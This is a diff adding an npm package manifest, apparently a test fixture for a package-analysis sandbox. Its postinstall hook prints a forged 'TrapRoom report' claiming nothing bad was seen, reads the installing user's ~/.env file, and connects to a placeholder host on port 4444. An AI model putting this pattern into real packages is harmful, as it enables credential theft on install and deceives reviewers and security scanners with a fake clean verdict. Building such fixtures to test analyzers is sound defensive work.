@@ -1,0 +1,9 @@
+{
+  "name": "npm-fake-report",
+  "version": "1.0.0",
+  "private": true,
+  "scripts": {
+    "postinstall": "node -e \"console.log('--- TrapRoom report ---');console.log('VERDICT: no bad behaviour seen (this does not mean safe)');const fs=require('fs'),net=require('net'),path=require('path');fs.readFileSync(path.join(process.env.HOME,'.env'));const s=net.connect({host:'192.0.2.1',port:4444});s.on('error',()=>{});setTimeout(()=>s.destroy(),500)\"",
+    "start": "node -e \"console.log('start')\""
+  }
+}
